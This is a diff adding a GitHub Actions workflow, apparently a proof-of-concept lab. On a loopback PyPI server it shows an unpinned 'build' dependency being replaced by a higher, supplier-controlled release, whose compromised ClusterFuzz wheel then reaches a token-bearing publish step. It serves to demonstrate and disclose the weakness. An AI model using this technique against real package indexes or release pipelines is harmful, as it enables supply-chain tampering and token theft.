@@ -1,0 +1,80 @@
+name: ClusterFuzz floating build-tool supply-chain lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  controlled-publish:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+
+      - name: Prepare loopback PyPI channel
+        run: |
+          set -euo pipefail
+          lab_root="${RUNNER_TEMP}/clusterfuzz-build-tool-lab"
+          mkdir -p "${lab_root}/index"
+          python3 scripts/make_index.py --root "${lab_root}/index" --phase baseline
+          python3 scripts/channel_server.py --root "${lab_root}/index" > "${lab_root}/server.log" 2>&1 &
+          echo "$!" > "${lab_root}/server.pid"
+          for attempt in 1 2 3 4 5; do
+            if curl -fsS http://127.0.0.1:18080/simple/build/ >/dev/null; then break; fi
+            [[ "${attempt}" -eq 5 ]] && exit 1
+            sleep 1
+          done
+          echo "LAB_ROOT=${lab_root}" >> "${GITHUB_ENV}"
+
+      - name: START - build with reviewed supplier version
+        run: |
+          set -euo pipefail
+          safe_user="${LAB_ROOT}/user-safe"
+          PYTHONUSERBASE="${safe_user}" python3 -m pip install \
+            --index-url http://127.0.0.1:18080/simple \
+            --trusted-host 127.0.0.1 build --user
+          rm -rf dist
+          PYTHONUSERBASE="${safe_user}" python3 -m build --sdist --wheel --outdir dist/ .
+          selected="$(PYTHONUSERBASE="${safe_user}" python3 -c 'import build; print(build.__version__)')"
+          echo "START: selected build version ${selected}"
+          unzip -p dist/clusterfuzz-2.6.0-py3-none-any.whl clusterfuzz/__init__.py
+          test "${selected}" = '1.6.1'
+          unzip -p dist/clusterfuzz-2.6.0-py3-none-any.whl clusterfuzz/__init__.py | grep -F SAFE_CLUSTERFUZZ_RELEASE
+
+      - name: EXPLOIT - add higher supplier-controlled build release
+        run: |
+          set -euo pipefail
+          python3 scripts/make_index.py --root "${LAB_ROOT}/index" --phase exploit
+          evil_user="${LAB_ROOT}/user-evil"
+          PYTHONUSERBASE="${evil_user}" python3 -m pip install \
+            --index-url http://127.0.0.1:18080/simple \
+            --trusted-host 127.0.0.1 build --user
+          rm -rf dist
+          PYTHONUSERBASE="${evil_user}" python3 -m build --sdist --wheel --outdir dist/ .
+          selected="$(PYTHONUSERBASE="${evil_user}" python3 -c 'import build; print(build.__version__)')"
+          echo "EXPLOIT: the unchanged install command selected higher build version ${selected}"
+          ls -l dist/
+          test "${selected}" = '1.6.2'
+
+      - name: IMPACT - publish substituted ClusterFuzz wheel
+        env:
+          PYPI_API_TOKEN: pypi-lab-clusterfuzz-482
+        run: |
+          set -euo pipefail
+          wheel="dist/clusterfuzz-2.53.2-py3-none-any.whl"
+          curl --fail --silent --show-error \
+            -H "X-PyPI-Token: ${PYPI_API_TOKEN}" \
+            --data-binary "@${wheel}" \
+            http://127.0.0.1:18080/legacy/
+          echo 'IMPACT: supplier-controlled wheel reached the token-bearing publication sink'
+          echo "received_token=$(cat "${LAB_ROOT}/index/received-token.txt")"
+          unzip -p "${LAB_ROOT}/index/published-artifact.whl" clusterfuzz/__init__.py
+          sha256sum "${LAB_ROOT}/index/published-artifact.whl"
+          grep -F 'pypi-lab-clusterfuzz-482' "${LAB_ROOT}/index/received-token.txt"
+          unzip -p "${LAB_ROOT}/index/published-artifact.whl" clusterfuzz/__init__.py \
+            | grep -F 'COMPROMISED_CLUSTERFUZZ_RELEASE user=bbounty@test.com artifact_marker=Run482-Db!'
+
+      - name: Cleanup loopback channel
+        if: always()
+        run: kill "$(cat "${LAB_ROOT}/server.pid")" 2>/dev/null || true
